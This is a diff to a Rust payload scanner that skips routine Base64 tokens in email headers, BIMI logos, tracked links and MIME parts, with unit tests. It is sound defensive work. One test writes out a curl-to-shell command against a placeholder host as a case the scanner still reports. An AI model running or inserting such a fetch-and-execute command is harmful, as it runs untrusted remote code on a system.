@@ -502,6 +502,14 @@ pub(crate) fn skip_reason(
     if should_skip_unknown_encoded_payload_for_text(&file_type, payload) {
         return Some("encoded fragment in a text or source file");
     }
+    if file_type == FileType::Text
+        && chain == ["base64"]
+        && !looks_like_actionable_payload_preview(&payload.preview)
+        && filefacts::fileid::detect_content(&payload.data).is_none()
+        && let Some(place) = mail_token_place(source, payload.original_offset)
+    {
+        return Some(place);
+    }
     if should_skip_unknown_svg_path_xor_base64_payload(&file_type, payload, source) {
         return Some("SVG path data misdecoded as xor/base64");
     }
@@ -512,6 +520,127 @@ pub(crate) fn skip_reason(
         return Some("xor fragment in a versioned .NET resource library");
     }
     None
+}
+
+/// Names the part of an RFC 5322 message where opaque Base64 at `offset` is
+/// routine: the header block, where relays and senders keep signatures, trace
+/// tokens and Base64 logos (BIMI), or a link, where it tracks the recipient.
+fn mail_token_place(source: &[u8], offset: usize) -> Option<&'static str> {
+    let end = mail_header_end(source)?;
+    if offset < end {
+        return Some("opaque token in a mail header");
+    }
+    is_inside_url(source, offset).then_some("opaque token in a mail link")
+}
+
+/// Where the header block of an RFC 5322 message ends, or `None` for any other
+/// text.
+fn mail_header_end(source: &[u8]) -> Option<usize> {
+    /// Headers of a much-relayed message run to tens of kilobytes.
+    const MAX_HEADER: usize = 256 * 1024;
+    let head = source.get(..source.len().min(MAX_HEADER)).unwrap_or(source);
+    let end = [&b"\n\n"[..], b"\r\n\r\n"]
+        .iter()
+        .filter_map(|blank| memchr::memmem::find(head, blank))
+        .min()?;
+    head.get(..end).is_some_and(has_mail_trace).then_some(end)
+}
+
+/// Whether `offset` is in a `BIMI-Indicator` header: the sender's brand logo,
+/// an SVG the receiving server fetched and stored as Base64.
+pub(crate) fn is_mail_brand_logo(source: &[u8], offset: usize) -> bool {
+    if mail_header_end(source).is_none_or(|end| offset >= end) {
+        return false;
+    }
+    source
+        .get(..offset)
+        .and_then(|before| {
+            // Folded lines continue the last field that starts in column one.
+            before
+                .rsplit(|&b| b == b'\n')
+                .find(|line| line.first().is_some_and(|b| !b.is_ascii_whitespace()))
+        })
+        .is_some_and(|field| {
+            field
+                .get(..15)
+                .is_some_and(|name| name.eq_ignore_ascii_case(b"bimi-indicator:"))
+        })
+}
+
+/// Whether `offset` continues a URL, which quoted-printable mail wraps with
+/// `=` at each line's end.
+fn is_inside_url(source: &[u8], offset: usize) -> bool {
+    /// Longest stretch of one link worth walking back over.
+    const MAX_URL: usize = 4096;
+    let Some(before) = source.get(offset.saturating_sub(MAX_URL)..offset) else {
+        return false;
+    };
+    let start = before
+        .iter()
+        .enumerate()
+        .rev()
+        .find(|&(at, b)| match b {
+            b'\n' => {
+                let line = before.get(..at).unwrap_or_default();
+                !line.strip_suffix(b"\r").unwrap_or(line).ends_with(b"=")
+            }
+            b'\r' => false,
+            _ => b.is_ascii_whitespace() || matches!(b, b'"' | b'\'' | b'<' | b'>' | b'(' | b')'),
+        })
+        .map_or(0, |(at, _)| at + 1);
+    before.get(start..).is_some_and(|run| {
+        memchr::memmem::find(run, b"https://").is_some()
+            || memchr::memmem::find(run, b"http://").is_some()
+    })
+}
+
+/// Whether a header block has the `Received:` line every relay adds and the
+/// `Message-ID:` line every sender does.
+fn has_mail_trace(header: &[u8]) -> bool {
+    let has = |name: &[u8]| {
+        header.split(|&b| b == b'\n').any(|line| {
+            line.get(..name.len())
+                .is_some_and(|l| l.eq_ignore_ascii_case(name))
+        })
+    };
+    has(b"received:") && has(b"message-id:")
+}
+
+/// Whether the encoded run at `offset` is a line of a message part whose own
+/// header declares Base64. Mail software encodes any part with non-ASCII text
+/// this way, so the encoding itself says nothing; what the part holds is
+/// analyzed on its own.
+pub(crate) fn is_declared_mime_body(source: &[u8], offset: usize) -> bool {
+    /// How far back the part's header may lie.
+    const WINDOW: usize = 64 * 1024;
+    let Some(before) = source.get(offset.saturating_sub(WINDOW)..offset) else {
+        return false;
+    };
+    let mut lines = before
+        .rsplit(|&b| b == b'\n')
+        .map(|line| line.strip_suffix(b"\r").unwrap_or(line));
+    // The run's own line up to it, then the encoded lines above, up to the
+    // blank line that ends the part's header.
+    let encoded = |line: &[u8]| {
+        line.iter()
+            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'/' | b'='))
+    };
+    if !lines.next().is_some_and(encoded) {
+        return false;
+    }
+    for line in lines.by_ref() {
+        if line.is_empty() {
+            break;
+        }
+        if !encoded(line) {
+            return false;
+        }
+    }
+    lines.take_while(|line| !line.is_empty()).any(|line| {
+        let line = line.to_ascii_lowercase();
+        line.strip_prefix(b"content-transfer-encoding:")
+            .is_some_and(|value| value.trim_ascii() == b"base64")
+    })
 }
 
 fn is_versioned_dotnet_resource_library(report: &types::AnalysisReport) -> bool {
@@ -534,6 +663,71 @@ mod tests {
             preview: preview.to_string(),
             original_offset: 0,
         }
+    }
+
+    const MAIL: &[u8] = b"Received: from a.example by b.example\r\nMessage-ID: <1@a.example>\r\nX-Trace: c2lnbmF0dXJlIGJ5dGVz\r\n\r\nBody c2lnbmF0dXJlIGJ5dGVz\r\n";
+
+    #[test]
+    #[allow(clippy::unwrap_used)]
+    fn mail_header_tokens_are_skipped_and_bodies_are_not() {
+        let report = types::AnalysisReport::new(types::TargetInfo::default());
+        let at = |needle: &[u8], preview: &str| {
+            let mut token = unknown(&["base64"], preview);
+            token.original_offset = memchr::memmem::rfind(needle, b"c2ln").unwrap();
+            token
+        };
+        let header = memchr::memmem::find(MAIL, b"\r\n\r\n").unwrap();
+        let in_header = at(&MAIL[..header], "signature bytes");
+        assert!(skip_reason(FileType::Text, &in_header, MAIL, &report).is_some());
+        let in_body = at(MAIL, "signature bytes");
+        assert_eq!(skip_reason(FileType::Text, &in_body, MAIL, &report), None);
+        // A command or a program in a header is worth reporting.
+        let command = at(&MAIL[..header], "curl -s https://a.example/x | sh");
+        assert_eq!(skip_reason(FileType::Text, &command, MAIL, &report), None);
+        // Two header-like lines do not make a file a message.
+        let notes = b"Message-ID: 1\nX-Trace: c2lnbmF0dXJlIGJ5dGVz\n\ntext";
+        let token = at(notes, "signature bytes");
+        assert_eq!(skip_reason(FileType::Text, &token, notes, &report), None);
+    }
+
+    #[test]
+    #[allow(clippy::unwrap_used)]
+    fn brand_logo_is_the_bimi_header_alone() {
+        let mail = b"Received: from a by b\r\nMessage-ID: <1@a>\r\nBIMI-Indicator: PHN2Zz48\r\n L3N2Zz4K\r\nX-Other: PHN2Zz49\r\n\r\nPHN2Zz50\r\n";
+        let at = |token: &[u8]| memchr::memmem::find(mail, token).unwrap();
+        assert!(is_mail_brand_logo(mail, at(b"PHN2Zz48")));
+        assert!(is_mail_brand_logo(mail, at(b"L3N2Zz4K")));
+        assert!(!is_mail_brand_logo(mail, at(b"PHN2Zz49")));
+        assert!(!is_mail_brand_logo(mail, at(b"PHN2Zz50")));
+    }
+
+    #[test]
+    #[allow(clippy::unwrap_used)]
+    fn mail_link_tokens_are_skipped_across_soft_breaks() {
+        let report = types::AnalysisReport::new(types::TargetInfo::default());
+        let skipped = |body: &str| {
+            let mail = format!("Received: from a by b\r\nMessage-ID: <1@a>\r\n\r\n{body}");
+            let mut token = unknown(&["base64"], "signature bytes");
+            token.original_offset = mail.find("c2ln").unwrap();
+            skip_reason(FileType::Text, &token, mail.as_bytes(), &report).is_some()
+        };
+        assert!(skipped(
+            "<a href=3D\"https://a.example/t/=\r\nc2lnbmF0dXJl\">x</a>"
+        ));
+        assert!(!skipped("see https://a.example/t and run\r\nc2lnbmF0dXJl"));
+        assert!(!skipped("\"https://a.example/\" c2lnbmF0dXJl"));
+    }
+
+    #[test]
+    #[allow(clippy::unwrap_used)]
+    fn only_a_declared_base64_part_is_a_mime_body() {
+        let part = b"--b\r\nContent-Type: text/plain\r\nContent-Transfer-Encoding: base64\r\n\r\naGVsbG8gd29ybGQ=\r\naGVsbG8gYWdhaW4=\r\n";
+        let last = memchr::memmem::rfind(part, b"aGVs").unwrap();
+        assert!(is_declared_mime_body(part, last));
+        let plain = b"Content-Transfer-Encoding: 7bit\n\naGVsbG8gd29ybGQ=\n";
+        assert!(!is_declared_mime_body(plain, 33));
+        let inline = b"Content-Transfer-Encoding: base64\n\nrun aGVsbG8gd29ybGQ=\n";
+        assert!(!is_declared_mime_body(inline, 39));
     }
 
     #[test]
